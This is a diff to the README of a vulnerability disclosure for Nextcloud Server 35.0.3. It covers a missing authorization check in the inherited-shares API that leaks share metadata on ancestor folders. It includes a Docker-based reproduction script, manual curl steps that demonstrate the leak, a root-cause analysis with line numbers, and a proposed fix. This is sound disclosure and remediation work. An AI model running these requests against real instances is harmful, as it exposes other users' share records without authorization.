@@ -1,66 +1,85 @@
-# Nextcloud Server 35.0.3: missing authorization in the share API
+# Nextcloud Server 35.0.3: missing authorization in `/shares/inherited`
 
-A recipient of a reshare-capable share can read share records that exist on ancestor folders
-the recipient cannot access. Metadata only: no file contents, no link tokens, no write
-primitive.
+A user who was given a reshare-capable share on `/A/C` can read the share records that exist
+on `/A`, even though the same user gets 404 from `GET /shares?path=/A`.
 
-The repository name predates the decision to file with VulDB. The package here is built for
-VulDB submission; `vuldb-submission.md` is the field-by-field copy source.
+Metadata only: no file contents, no link tokens, no write primitive.
 
-| | |
-|---|---|
-| Vendor | Nextcloud |
-| Product | Nextcloud Server |
-| Version | 35.0.3 |
-| Component | `files_sharing`, shipped and enabled by default |
-| Route | `GET /ocs/v2.php/apps/files_sharing/api/v1/shares/inherited?path=<path>` |
-| CWE | CWE-862 Missing Authorization |
-| CVSS 3.1 | `AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:N/A:N` (4.3, Medium) |
+## Run it
 
-## What happens
+```bash
+git clone https://github.com/ZSH402/HackerOne-submission-Nextcloud-server
+cd HackerOne-submission-Nextcloud-server
+bash poc.sh
+```
 
-`ShareAPIController::getInheritedShares()` walks the ancestor chain of the path it is given
-and formats every share found on each ancestor, while impersonating the real owner of the
-node. It is the only share reading path in that controller which never calls
-`canAccessShare()`.
+Takes about two minutes. The script starts a throwaway `nextcloud:apache` container on port
+18099, installs sqlite, creates four accounts, builds the folder structure, creates both
+shares, then prints every request next to its real response. The container is removed on
+exit. Docker is the only requirement.
 
-A user who was given a reshare-capable share on `/A/C` can therefore read the share records
-that exist on `/A`, even though `GET /shares?path=/A` returns 404 for that same user.
+## Or by hand
 
-## Repository layout
+`$B` is your instance base URL. Accounts: `alice`, `bob`, `carol`, `dave`, password
+`Pass-<name>-123!`.
 
-| Path | Content |
-|---|---|
-| `vuldb-submission.md` | 填表清单：每个字段中文标注加可直接复制的英文 |
-| `cve-summary.txt` | CNA 模板摘要，单行 |
-| `technical-details.md` | 根因、代码路径、行号、可达性分析 |
-| `remediation.md` | 两种修法的 before/after 代码 |
-| `poc/nextcloud-repro.sh` | 一键复现，从起容器到清理约两分钟 |
-| `evidence/` | 四张截图，每张同一画面内含命令与实际输出 |
-| `DISCLOSURE-TIMELINE.md` | 披露时间线与 vendor 通知状态 |
+```bash
+# 1. alice creates the folders
+curl -u 'alice:Pass-alice-123!' -X MKCOL "$B/remote.php/dav/files/alice/A"
+curl -u 'alice:Pass-alice-123!' -X MKCOL "$B/remote.php/dav/files/alice/A/C"
+
+# 2. alice shares /A/C with bob, granting reshare (17 = READ|SHARE)
+curl -u 'alice:Pass-alice-123!' -H 'OCS-APIRequest: true' -H 'Accept: application/json' \
+  -X POST "$B/ocs/v2.php/apps/files_sharing/api/v1/shares" \
+  -d 'path=/A/C&shareType=0&shareWith=bob&permissions=17'
+
+# 3. alice shares /A with carol. This is the record that leaks.
+curl -u 'alice:Pass-alice-123!' -H 'OCS-APIRequest: true' -H 'Accept: application/json' \
+  -X POST "$B/ocs/v2.php/apps/files_sharing/api/v1/shares" \
+  -d 'path=/A&shareType=0&shareWith=carol&permissions=1&note=MARKER-Q3-budget'
+
+# 4. bob cannot list /A          -> 404
+curl -u 'bob:Pass-bob-123!' -H 'OCS-APIRequest: true' -H 'Accept: application/json' \
+  "$B/ocs/v2.php/apps/files_sharing/api/v1/shares?path=/A"
+
+# 5. but inherited on /C returns carol's share on /A   -> 200
+curl -u 'bob:Pass-bob-123!' -H 'OCS-APIRequest: true' -H 'Accept: application/json' \
+  "$B/ocs/v2.php/apps/files_sharing/api/v1/shares/inherited?path=/C"
+```
+
+Step 5 returns `share_with: carol`, `note: MARKER-Q3-budget`, `file_target: /A`,
+`storage_id: home::alice`, `token: null`.
 
 ## Evidence
 
 | File | Shows |
 |---|---|
-| `evidence/1-bob-cannot-list-A.png` | control: 404 when listing `/A` |
-| `evidence/2-bob-reads-carol-share.png` | the leak: 200 returning carol's share |
-| `evidence/3-cache-ruled-out.png` | delete then replay returns empty, recreate returns the new note |
-| `evidence/4-link-share-token-null.png` | link share visible but `token`/`url`/`password` null |
+| `evidence/1-bob-cannot-list-A.png` | step 4, the 404 |
+| `evidence/2-bob-reads-carol-share.png` | step 5, carol's record |
+| `evidence/3-cache-ruled-out.png` | share deleted returns empty, recreated returns the new note |
+| `evidence/4-link-share-token-null.png` | link share visible, `token`/`url`/`password` null |
 
-## Line numbers
+Each screenshot shows the command and the raw response in the same frame.
 
-Taken from the files shipped inside the official `nextcloud:apache` image, which are identical
-to the 35.0.3 tag:
+## Root cause
 
-- `ShareAPIController.php` md5 `609d801db45de0e477d4f4c0dc9a0c5a`, function at line 1127
-- `DefaultShareProvider.php` md5 `3def5f73c8bd32dfbd5376f4335cf844`, filter at lines 739-755
+`getInheritedShares()` at `apps/files_sharing/lib/Controller/ShareAPIController.php:1127`
+walks the ancestor chain and calls `getFormattedShares($owner, $node, false, true)` at line
+1181, so the walk runs as the real owner with `reShares = true`. Line 1139 only checks that
+the caller holds `PERMISSION_SHARE` on the requested node.
 
-## Reproduce
+In `lib/private/Share20/DefaultShareProvider.php`, the uid constraint is added under two
+conditions: `$reshares === false` (line 739), or `$reshares === true` and `$node === null`
+(line 742). This call satisfies neither, so the query is filtered by `file_source` alone
+(line 754) and returns every share on that ancestor.
 
-```
-bash poc/nextcloud-repro.sh
-```
+`canAccessShare()` (line 1493) is called from lines 503, 547, 850, 1254, 1466 and 2151.
+`getInheritedShares` is the only share read path in the controller that never calls it.
 
-Requires Docker. The script starts a throwaway container on port 18099, installs sqlite, and
-prints every request with its real response. The container is removed on exit.
+Line numbers are from the files inside the official `nextcloud:apache` image, identical to
+the 35.0.3 tag.
+
+## Fix
+
+In the loop at line 1181, skip entries where `canAccessShare()` returns false. That is what
+the other six paths already do.
